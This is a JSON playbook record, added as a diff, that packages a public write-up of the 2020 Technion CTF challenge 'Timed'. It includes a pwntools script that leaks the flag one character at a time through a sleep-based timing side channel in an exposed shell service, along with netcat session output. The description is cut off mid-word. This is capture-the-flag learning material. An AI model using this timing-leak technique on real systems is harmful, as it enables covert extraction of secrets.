@@ -1,0 +1,125 @@
+{
+  "id": "dvd848-ctfs-34b1a4ba199e",
+  "technique_id": "TECH-411B5E5D58E2E827",
+  "name": "Timed",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "general",
+  "platform": "2020 Technion",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Let's connect to the attached service: So this challenge has a similar concept to what we saw in Bashed, but instead of returning us the SHA256 of the command's output, we get its execution time. Just like before, our strategy will be to try and leak the flag character by character. For that, we'll need to somehow distinguish between the different characters based on their value. The sleep command seems like a great candidate: It simply postpones execution for the duration given to it: We can assume that we'll be able to iterate the flag character after character using the same technique we've used in Bashed: grep -h -r cstechnion | cut -c . So, given a character from the flag, how do we tim",
+  "concept": "Let's connect to the attached service: So this challenge has a similar concept to what we saw in Bashed, but instead of returning us the SHA256 of the command's output, we get its execution time. Just like before, our strategy will be to try and leak the flag character by character. For that, we'll need to somehow distinguish between the different characters based on their value. The sleep command seems like a great candidate: It simply postpones execution for the duration given to it: We can assume that we'll be able to iterate the flag character after character using the same technique we've used in Bashed: grep -h -r cstechnion | cut -c . So, given a character from the flag, how do we tim",
+  "objective": "Reproduce the documented solution for Timed and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Solution"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2020_Technion/Timed.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2020_Technion/Timed.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:55:44.610083+00:00",
+    "content_sha256": "9435c7eeb95f62c811a9376dba21fe6308b3d4ff53fe8aea477f5774cceaa98e",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "93fc6a9c38a1c641b6bbb58395f98336ba2bdbe6f9124a25f6de9ea2d9c525b0",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2020_Technion/Timed.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2020_Technion/Timed.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:55:44.610113+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Timed",
+      "general",
+      "2020 Technion"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "Let's connect to the attached service: So this challenge has a similar concept to what we saw in Bashed, but instead of returning us the SHA256 of the command's output, we get its execution time. Just like before, our strategy will be to try and leak the flag character by character. For that, we'll need to somehow distinguish between the different characters based on their value. The sleep command seems like a great candidate: It simply postpones execution for the duration given to it: We can as",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport string\nimport itertools\n\ndef get_timing(r, commnad):\n    r.sendlineafter(\"$ \", commnad)\n    output = r.recvline()\n    return output.decode(\"ascii\").strip()\n\ndef connect():\n    return remote(\"ctf.cs.technion.ac.il\", 4015)\n\ndef get_flag():\n    flag = \"\"\n\n    r = connect()\n    with log.progress('Leaking flag... ') as p:\n        while True:\n            try:\n                for i in itertools.count(start = len(flag) + 1):\n                    p.status(f\"Brute-forcing character #{i}, partial flag: {flag}\")\n                    for ascii_val in range(ord(' '), ord(\"~\")):\n                        out = get_timing(r, f\"if [ {ascii_val} -eq $(grep -h -r cstechnion |  cut -c {i} | tr -d '\\\\n' | od -A n -t d1 | xargs | cut -d ' ' -f1) ]; then sleep 1; fi\")\n                        out = out.replace(\"Execution Time: \", \"\")\n                        if out[0] == '1':\n                            flag += chr(ascii_val)\n                            break\n                    else:\n                        raise RuntimeError(\"Can't find flag\")\n                \n                    if flag[-1] == \"}\":\n                        return flag\n            except EOFError:\n                log.info(\"Disconnected from server, reconnecting...\")\n                log.info(f\"Flag so far: {flag}\")\n                r = connect()\n\nflag = get_flag()\nlog.success(f\"Flag: {flag}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/technion/Timed# nc ctf.cs.technion.ac.il 4015\n$ ls -al\nExecution Time: 0.006\n...\nroot@kali:/media/sf_CTFs/technion/Timed# nc ctf.cs.technion.ac.il 4015\n$ sleep 3\nExecution Time: 3.005\n...\nroot@kali:/media/sf_CTFs/technion/Timed# python3 solve.py\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[+] Leaking flag... : Done\n[*] Disconnected from server, reconnecting...\n[*] Flag so far: cstec\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[*] Disconnected from server, reconnecting...\n[*] Flag so far: cstechnion\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[*] Disconnected from server, reconnecting...\n[*] Flag so far: <REDACTED_FLAG>\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[*] Disconnected from server, reconnecting...\n[*] Flag so far: <REDACTED_FLAG>\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[*] Disconnected from server, reconnecting...\n[*] Flag so far: <REDACTED_FLAG>\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[+] Flag: <REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "Let's connect to the attached service: So this challenge has a similar concept to what we saw in Bashed, but instead of returning us the SHA256 of the command's output, we get its execution time. Just like before, our strategy will be to try and leak the flag character by character. For that, we'll need to somehow distinguish between the different characters based on their value. The sleep command seems like a great candidate: It simply postpones execution for the duration given to it: We can as",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport string\nimport itertools\n\ndef get_timing(r, commnad):\n    r.sendlineafter(\"$ \", commnad)\n    output = r.recvline()\n    return output.decode(\"ascii\").strip()\n\ndef connect():\n    return remote(\"ctf.cs.technion.ac.il\", 4015)\n\ndef get_flag():\n    flag = \"\"\n\n    r = connect()\n    with log.progress('Leaking flag... ') as p:\n        while True:\n            try:\n                for i in itertools.count(start = len(flag) + 1):\n                    p.status(f\"Brute-forcing character #{i}, partial flag: {flag}\")\n                    for ascii_val in range(ord(' '), ord(\"~\")):\n                        out = get_timing(r, f\"if [ {ascii_val} -eq $(grep -h -r cstechnion |  cut -c {i} | tr -d '\\\\n' | od -A n -t d1 | xargs | cut -d ' ' -f1) ]; then sleep 1; fi\")\n                        out = out.replace(\"Execution Time: \", \"\")\n                        if out[0] == '1':\n                            flag += chr(ascii_val)\n                            break\n                    else:\n                        raise RuntimeError(\"Can't find flag\")\n                \n                    if flag[-1] == \"}\":\n                        return flag\n            except EOFError:\n                log.info(\"Disconnected from server, reconnecting...\")\n                log.info(f\"Flag so far: {flag}\")\n                r = connect()\n\nflag = get_flag()\nlog.success(f\"Flag: {flag}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/technion/Timed# nc ctf.cs.technion.ac.il 4015\n$ ls -al\nExecution Time: 0.006\n...\nroot@kali:/media/sf_CTFs/technion/Timed# nc ctf.cs.technion.ac.il 4015\n$ sleep 3\nExecution Time: 3.005\n...\nroot@kali:/media/sf_CTFs/technion/Timed# python3 solve.py\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[+] Leaking flag... : Done\n[*] Disconnected from server, reconnecting...\n[*] Flag so far: cstec\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[*] Disconnected from server, reconnecting...\n[*] Flag so far: cstechnion\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[*] Disconnected from server, reconnecting...\n[*] Flag so far: <REDACTED_FLAG>\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[*] Disconnected from server, reconnecting...\n[*] Flag so far: <REDACTED_FLAG>\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[*] Disconnected from server, reconnecting...\n[*] Flag so far: <REDACTED_FLAG>\n[+] Opening connection to ctf.cs.technion.ac.il on port 4015: Done\n[+] Flag: <REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:55:44.997295+00:00",
+  "updated_at": "2026-11-26T14:20:23.070464+00:00"
+}
